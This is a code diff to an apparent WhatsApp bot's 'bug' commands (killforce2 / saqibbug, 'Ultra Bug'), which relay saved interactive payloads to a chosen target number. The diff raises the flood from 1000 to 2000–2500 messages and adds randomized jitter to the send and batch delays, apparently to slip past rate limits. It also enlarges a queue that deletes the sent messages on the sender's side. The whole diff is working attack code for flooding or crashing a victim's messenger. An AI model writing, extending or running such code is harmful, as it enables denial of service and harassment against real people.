@@ -764,6 +764,12 @@ async function resolveRelayTargetAndCount(sock, from, msg, args = [], cmdExample
     return { targetJid, count, mentionedJids };
 }
 
+function randomBetween(minMs, maxMs) {
+    const lo = Math.max(0, Number(minMs) || 0);
+    const hi = Math.max(lo, Number(maxMs) || lo);
+    return lo + Math.floor(Math.random() * (hi - lo + 1));
+}
+
 async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [], options = {}) {
     const {
         payloadPath,
@@ -776,7 +782,9 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         maxCount = 10,
         batchSize = 0,
         batchDelayMs = 0,
+        batchDelayMaxMs = 0,
         stepDelayMs = 250,
+        stepDelayMaxMs = 0,
         batchProductInsert = false,
         defaultDeliveryMode = 'viewonce'
     } = options;
@@ -800,11 +808,19 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         return await sock.sendMessage(from, { text: `❌ *${label} payload invalid ya empty hai!*` }, { quoted: msg });
     }
 
+    const formatDelayRange = () => {
+        const minS = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
+        if (batchDelayMaxMs > batchDelayMs) {
+            const maxS = (batchDelayMaxMs / 1000).toFixed(1).replace(/\.0$/, '');
+            return `${minS}-${maxS}s random`;
+        }
+        return `${minS}s`;
+    };
+
     const firstArg = String(cleanedArgs[0] || '').trim();
     if (/^(help|info|usage|\?)$/i.test(firstArg)) {
-        const delaySec = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
         const delayLine = batchSize > 0 && batchDelayMs > 0
-            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${batchProductInsert ? '1x product + ' : ''}${delaySec}s delay`
+            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${formatDelayRange()} delay`
             : '';
         return await sock.sendMessage(from, {
             text:
@@ -877,9 +893,8 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
     if (count > 10 || deliveryMode !== 'viewonce') {
-        const delaySec = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
         const batchNote = batchSize > 0
-            ? ` (har 5 par emoji call, har ${batchSize} par ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${delaySec}s delay)`
+            ? ` (har 5 par emoji call, har ${batchSize} par ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${formatDelayRange()} delay)`
             : '';
         await sock.sendMessage(from, {
             text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
@@ -888,7 +903,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const trackedFloodIds = [];
     const deleteQueue = (!skipDeleteForMe && typeof sock?.chatModify === 'function')
-        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 1300 })
+        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 2600 })
         : null;
     let sentCount = 0;
     let failCount = 0;
@@ -949,6 +964,13 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         ? buildPureCallRequestInteractive()
         : null;
 
+    const getStepPause = () => {
+        if (stepDelayMaxMs > stepDelayMs) {
+            return randomBetween(stepDelayMs, stepDelayMaxMs);
+        }
+        return stepDelayMs;
+    };
+
     try {
         for (let i = 0; i < count; i++) {
             let hadError = false;
@@ -998,7 +1020,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                     await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 220, 300);
                 }
                 if (deliveryMode === 'ultra' && !hadError && (i + 1) % 5 === 0 && ultraCallInteractive) {
-                    await sleep(stepDelayMs);
+                    await sleep(getStepPause());
                     try {
                         await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
                     } catch (emojiErr) {
@@ -1007,10 +1029,14 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                 }
                 const isBatchBoundary = batchSize > 0 && (i + 1) % batchSize === 0;
                 if (isBatchBoundary) {
-                    if (batchDelayMs > 0) {
-                        const preDelay = (batchProductInsert && deliveryMode === 'ultra' && ultraOrderInteractive && !hadError)
-                            ? Math.max(Math.round(batchDelayMs * 0.65), 250)
-                            : batchDelayMs;
+                    const totalBatchDelay = batchDelayMs > 0
+                        ? (batchDelayMaxMs > batchDelayMs ? randomBetween(batchDelayMs, batchDelayMaxMs) : batchDelayMs)
+                        : 0;
+                    const preRatio = 0.45 + Math.random() * 0.25;
+                    if (totalBatchDelay > 0) {
+                        const preDelay = (batchProductInsert && deliveryMode === 'ultra' && !hadError)
+                            ? Math.max(Math.round(totalBatchDelay * preRatio), 300)
+                            : totalBatchDelay;
                         await sleep(preDelay);
                     }
                     if (batchProductInsert && deliveryMode === 'ultra' && !hadError) {
@@ -1020,7 +1046,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             } catch (saqibErr) {
                                 console.error(`[${label}] Batch mr saqib call insert at ${i + 1}/${count} failed:`, saqibErr?.message || saqibErr);
                             }
-                            await sleep(stepDelayMs);
+                            await sleep(getStepPause());
                         }
                         if (ultraOrderInteractive) {
                             try {
@@ -1029,8 +1055,8 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                                 console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
                             }
                         }
-                        if (batchDelayMs > 0) {
-                            const postDelay = Math.max(batchDelayMs - Math.round(batchDelayMs * 0.65), stepDelayMs);
+                        if (totalBatchDelay > 0) {
+                            const postDelay = Math.max(totalBatchDelay - Math.round(totalBatchDelay * preRatio), stepDelayMs);
                             await sleep(postDelay);
                         }
                     }
@@ -1038,7 +1064,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                         try { global.gc(); } catch (_) {}
                     }
                 } else {
-                    const pauseMs = hadError ? Math.max(stepDelayMs, 1500) : stepDelayMs;
+                    const pauseMs = hadError ? Math.max(stepDelayMs, 1500) : getStepPause();
                     await sleep(pauseMs);
                 }
             }
@@ -1085,11 +1111,13 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         cmdExample: '.saqibbug',
         accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
         reactEmoji: '⚡',
-        defaultCount: 1000,
-        maxCount: 1500,
-        batchSize: 50,
-        batchDelayMs: 900,
+        defaultCount: 2000,
+        maxCount: 2500,
+        batchSize: 100,
+        batchDelayMs: 1800,
+        batchDelayMaxMs: 4200,
         stepDelayMs: 25,
+        stepDelayMaxMs: 40,
         batchProductInsert: true,
         defaultDeliveryMode: 'ultra'
     });
@@ -1305,7 +1333,7 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
     const liveStatusBlock =
         `╭───〔 🛡️ ${toSansBold('LIVE BUG ACCESS')} 〕───┈⊷\n` +
         `┃ 🐞 ${toSansBold('Mini Bug')}: _${bugStatus}_ (Default 5x, max 10)\n` +
-        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (1000x fast Call Req, har 5 par emoji, har 50 par saqib+product)\n` +
+        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (2000x random speed, har 100 par random delay)\n` +
         `┃ 📞 ${toSansBold('Safe Call')}: _.saqibbug callreq_ (Native Call)\n` +
         `╰━━━━━━━━━━━━━━━━━━┈⊷\n\n`;
 
